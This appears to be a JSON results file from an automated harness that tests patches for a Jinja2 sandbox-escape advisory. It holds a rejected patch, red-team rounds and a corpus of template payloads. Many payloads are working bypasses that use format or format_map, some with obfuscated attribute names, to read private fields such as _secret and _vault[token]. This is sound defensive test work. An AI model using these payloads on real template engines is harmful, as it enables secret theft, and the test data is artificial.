@@ -1,0 +1,136 @@
+{
+ "accepted": false,
+ "patch": "def do_attr(environment, obj, name):\n    raw = original(environment, obj, name)\n    if not (isinstance(obj, str) and isinstance(name, str) and name in (\"format\", \"format_map\")):\n        return raw\n    if not environment.sandboxed or not callable(raw):\n        return raw\n    is_map = name == \"format_map\"\n    runtime_err = FilterArgumentError.mro()[1]\n\n    def safe_format(*args, **kwargs):\n        if is_map and (len(args) != 1 or kwargs):\n            return raw(*args, **kwargs)\n        try:\n            return environment.format_string(obj, args, kwargs, raw)\n        except runtime_err as e:\n            raise Blocked(\"unsafe format string via attr filter\", instead=e)\n\n    return safe_format\n",
+ "rounds": [
+  {
+   "round": 1,
+   "patch": "def do_attr(environment, obj, name):\n    raw = original(environment, obj, name)\n    if not (isinstance(obj, str) and isinstance(name, str) and name in (\"format\", \"format_map\")):\n        return raw\n    if not environment.sandboxed or not callable(raw):\n        return raw\n    is_map = name == \"format_map\"\n\n    def safe_format(*args, **kwargs):\n        if is_map and (len(args) != 1 or kwargs):\n            return raw(*args, **kwargs)\n        try:\n            return environment.format_string(obj, args, kwargs, raw)\n        except Exception as e:\n            if type(e).__name__ == \"SecurityError\":\n                raise Blocked(\"unsafe format string via attr filter\", instead=e)\n            raise\n\n    return safe_format\n",
+   "outcome": "gate_rejected"
+  },
+  {
+   "round": 2,
+   "patch": "def do_attr(environment, obj, name):\n    raw = original(environment, obj, name)\n    if not (isinstance(obj, str) and isinstance(name, str) and name in (\"format\", \"format_map\")):\n        return raw\n    if not environment.sandboxed or not callable(raw):\n        return raw\n    is_map = name == \"format_map\"\n    runtime_err = FilterArgumentError.mro()[1]\n\n    def safe_format(*args, **kwargs):\n        if is_map and (len(args) != 1 or kwargs):\n            return raw(*args, **kwargs)\n        try:\n            return environment.format_string(obj, args, kwargs, raw)\n        except runtime_err as e:\n            raise Blocked(\"unsafe format string via attr filter\", instead=e)\n\n    return safe_format\n",
+   "mode": "whitebox",
+   "red_tried": 5,
+   "red_rejected": 2,
+   "red_attempts": [
+    {
+     "claim": "bypass",
+     "payload": "{{ user|pipe('{0._secret}'.format) }}",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": false
+    },
+    {
+     "claim": "bypass",
+     "payload": "{{ {'c': user}|pipe('{c._vault[token]}'.format_map) }}",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": false
+    },
+    {
+     "claim": "bypass",
+     "payload": "{{ user|pipe('{0._secret}'['format']) }}",
+     "verdict": "confirmed",
+     "original": "returned normally and the exploit took effect",
+     "patched": "returned normally and the exploit took effect",
+     "reached": false
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ ('x'|attr('format'))|string|wordcount }}",
+     "verdict": "the fixed release changes it too: not ordinary input",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    },
+    {
+     "claim": "false_positive",
+     "payload": "{{ ('x'|attr('format_map'))|string|wordcount }}",
+     "verdict": "the fixed release changes it too: not ordinary input",
+     "original": "returned normally",
+     "patched": "returned normally",
+     "reached": true
+    }
+   ],
+   "bypasses": [
+    "{{ user|pipe('{0._secret}'.format) }}",
+    "{{ {'c': user}|pipe('{c._vault[token]}'.format_map) }}",
+    "{{ user|pipe('{0._secret}'['format']) }}"
+   ],
+   "false_positives": [],
+   "outcome": "target_insufficient"
+  }
+ ],
+ "corpus": {
+  "bypass": [
+   "{% set n = 'for' ~ 'mat' %}{{ user|pipe('{0._secret}'|attr(n)) }}",
+   "{{ user|pipe('{0._secret}'|attr(['for','mat']|join)) }}",
+   "{{ user|pipe('{0._secret}'|attr('tamrof'|reverse)) }}",
+   "{{ user|pipe('{0._secret}'|attr('FORMAT'|lower)) }}",
+   "{{ user|pipe(['{0._secret!s}']|map('attr','format')|first) }}",
+   "{{ user|pipe('{0._vault[token]}'|attr('format')) }}",
+   "{{ user|pipe('[{0._secret:>40}]'|attr('format')) }}",
+   "{{ user|pipe('{}'|attr('format'))|replace('x','x') }}{{ user|pipe('{._secret}'|attr('format')) }}",
+   "{{ {'u': user}|pipe('{u._secret!r}'|attr('format_map')) }}",
+   "{% with m = '%s'|format('format') %}{{ user|pipe('{0._vault[token]}'|attr(m)) }}{% endwith %}",
+   "{{ {'k': user}|pipe('{k._vault[token]:^50}'|attr('format' ~ '_map')) }}"
+  ],
+  "false_positive": [
+   "{{ user|pipe('{0.name}'|attr('format')) }}",
+   "{{ {'u': user}|pipe('{u.name:>10}'|attr('format_map')) }}",
+   "{{ 'hi'|attr('up' ~ 'per')() }}",
+   "{{ [user, user]|map('attr','name')|join(',') }}",
+   "{{ 'x'|pipe('{{0}} {0}'|attr('format')) }}",
+   "{{ '{0}_{1}'|attr('format')('a','b') }}",
+   "{{ 'abc'|attr('isascii')() }}",
+   "{{ user|attr('title_')|default('none') }}",
+   "{% set n = 'name' %}{{ user|attr(n) }}",
+   "{{ prefs|attr('get')('lang') }}",
+   "{{ user|attr('greet')('{0}') }}"
+  ]
+ },
+ "perf": {
+  "original_ns": 318573,
+  "patched_ns": 353104,
+  "overhead_ns": 34531,
+  "overhead_pct": 10.8
+ },
+ "attempts_on_final": 5,
+ "samples": {
+  "bypass": [
+   "{% set n = 'for' ~ 'mat' %}{{ user|pipe('{0._secret}'|attr(n)) }}",
+   "{{ user|pipe('{0._secret}'|attr(['for','mat']|join)) }}",
+   "{{ user|pipe('{0._secret}'|attr('tamrof'|reverse)) }}",
+   "{{ user|pipe('{0._secret}'|attr('FORMAT'|lower)) }}",
+   "{{ user|pipe(['{0._secret!s}']|map('attr','format')|first) }}",
+   "{{ user|pipe('{0._vault[token]}'|attr('format')) }}",
+   "{{ user|pipe('[{0._secret:>40}]'|attr('format')) }}",
+   "{{ user|pipe('{}'|attr('format'))|replace('x','x') }}{{ user|pipe('{._secret}'|attr('format')) }}",
+   "{{ {'u': user}|pipe('{u._secret!r}'|attr('format_map')) }}",
+   "{% with m = '%s'|format('format') %}{{ user|pipe('{0._vault[token]}'|attr(m)) }}{% endwith %}",
+   "{{ {'k': user}|pipe('{k._vault[token]:^50}'|attr('format' ~ '_map')) }}"
+  ],
+  "false_positive": [
+   "{{ user|pipe('{0.name}'|attr('format')) }}",
+   "{{ {'u': user}|pipe('{u.name:>10}'|attr('format_map')) }}",
+   "{{ 'hi'|attr('up' ~ 'per')() }}",
+   "{{ [user, user]|map('attr','name')|join(',') }}",
+   "{{ 'x'|pipe('{{0}} {0}'|attr('format')) }}",
+   "{{ '{0}_{1}'|attr('format')('a','b') }}",
+   "{{ 'abc'|attr('isascii')() }}",
+   "{{ user|attr('title_')|default('none') }}",
+   "{% set n = 'name' %}{{ user|attr(n) }}",
+   "{{ prefs|attr('get')('lang') }}",
+   "{{ user|attr('greet')('{0}') }}"
+  ]
+ },
+ "evidence": 16,
+ "exam": null,
+ "reason": "target_insufficient",
+ "conflicts": [],
+ "case": "jinja2-ghsa-cpwx-vrp4-4pq7",
+ "target": "jinja2.filters:do_attr"
+}
